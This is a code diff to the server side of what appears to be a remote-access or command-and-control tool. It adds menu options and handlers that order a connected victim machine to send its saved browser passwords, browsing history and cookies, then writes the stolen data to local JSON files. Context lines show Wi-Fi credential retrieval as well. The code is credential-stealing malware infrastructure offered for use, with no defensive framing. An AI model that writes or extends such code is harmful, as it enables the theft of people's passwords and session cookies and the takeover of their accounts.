@@ -261,11 +261,118 @@ async def handle_client_specific(
     return None
 
 
+async def _save_browser_data(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+    data_type: str,
+) -> Optional[bool]:
+    """Internal helper to fetch and save browser data."""
+    server.send_json(client, {"type": "command", "content": command})
+    response = server.read_json(client)
+
+    if not response:
+        return None
+
+    content = str(response.get("content", ""))
+    status = response.get("status", "success")
+
+    if status == "error":
+        log(content, severity="error")
+        return True
+
+    # Saving logic
+    default_filename = f"browser_{data_type}.json"
+    user_path = await text_prompt(
+        f"Where do you want to save the {data_type}?", default=default_filename
+    )
+    user_path = user_path.strip()
+    if not user_path:
+        return True
+
+    path = pathlib.Path(user_path)
+    directory = path.parent
+    filename = path.name
+
+    if directory:
+        directory.mkdir(parents=True, exist_ok=True)
+
+    safe_filename = secure_filename(filename)
+    full_path = directory / safe_filename
+
+    if full_path.exists():
+        if not await confirm_prompt(
+            f"The file {full_path} already exists. Do you want to overwrite?",
+            default=False,
+        ):
+            return True
+
+    with open(full_path, "w") as file:
+        try:
+            parsed_content = json.loads(content)
+            json.dump(parsed_content, file, indent=4)
+        except json.JSONDecodeError:
+            file.write(content)
+
+    log(f"Data saved to {full_path}", severity="success")
+    return True
+
+
+async def handle_browser_data(
+    server: "Server",
+    client: socket.socket,
+) -> Optional[bool]:
+    """Interactively select what browser data to fetch."""
+    choices = [
+        questionary.Choice("Fetch Saved Password(s)", value="passwords"),
+        questionary.Choice("Fetch Browser History", value="history"),
+        questionary.Choice("Fetch Browser Cookies", value="cookies"),
+        questionary.Choice("Fetch All (Password, History, and Cookie)", value="all"),
+    ]
+
+    selected = await select_prompt("Select browser data to extract:", choices)
+    if not selected:
+        return True
+
+    # Map selection to client-side sub-commands
+    command_map = {
+        "passwords": CommandID.GET_PASSWORDS,
+        "history": CommandID.GET_HISTORY,
+        "cookies": CommandID.GET_COOKIES,
+        "all": CommandID.GET_BROWSER_ALL,
+    }
+
+    return await _save_browser_data(server, client, command_map[selected], selected)
+
+
 async def handle_app_specific(
     server: "Server",
     client: socket.socket,
     command: str,
 ) -> Optional[bool]:
+    if command == CommandID.GET_BROWSER_DATA:
+        return await handle_browser_data(server, client)
+
+    if command == CommandID.GET_PASSWORDS:
+        return await _save_browser_data(
+            server, client, CommandID.GET_PASSWORDS, "passwords"
+        )
+
+    if command == CommandID.GET_HISTORY:
+        return await _save_browser_data(
+            server, client, CommandID.GET_HISTORY, "history"
+        )
+
+    if command == CommandID.GET_COOKIES:
+        return await _save_browser_data(
+            server, client, CommandID.GET_COOKIES, "cookies"
+        )
+
+    if command == CommandID.GET_BROWSER_ALL:
+        return await _save_browser_data(
+            server, client, CommandID.GET_BROWSER_ALL, "all"
+        )
+
     server.send_json(client, {"type": "command", "content": command})
     response = server.read_json(client)
 
@@ -274,47 +381,7 @@ async def handle_app_specific(
 
     content = str(response.get("content", ""))
 
-    if command == CommandID.GET_PASSWORDS:
-        user_path = await text_prompt(
-            "Where do you want to save the passwords?", default="passwords.json"
-        )
-        user_path = user_path.strip()
-        if not user_path:
-            return None
-
-        # Split path
-        path = pathlib.Path(user_path)
-        directory = path.parent
-        filename = path.name
-
-        # Ensuring directory exists (if provided)
-        if directory:
-            directory.mkdir(parents=True, exist_ok=True)
-
-        # Sanitize filename
-        safe_filename = secure_filename(filename)
-        full_path = directory / safe_filename
-
-        # Check for overwrite
-        if full_path.exists():
-            if not await confirm_prompt(
-                f"The file {full_path} already exists. Do you want to overwrite?",
-                default=False,
-            ):
-                return None
-
-        # Write the content
-        with open(full_path, "w") as file:
-            try:
-                parsed_content = json.loads(content)
-                json.dump(parsed_content, file, indent=4)
-            except json.JSONDecodeError:
-                # Saving content as a plaintext
-                file.write(content)
-
-        log(f"Password(s) saved to {full_path}", severity="success")
-
-    elif command in (CommandID.LIST_WIFI,) or command.startswith(CommandID.GET_WIFI):
+    if command in (CommandID.LIST_WIFI,) or command.startswith(CommandID.GET_WIFI):
         sys.stdout.write(content + "\n")
 
     return None
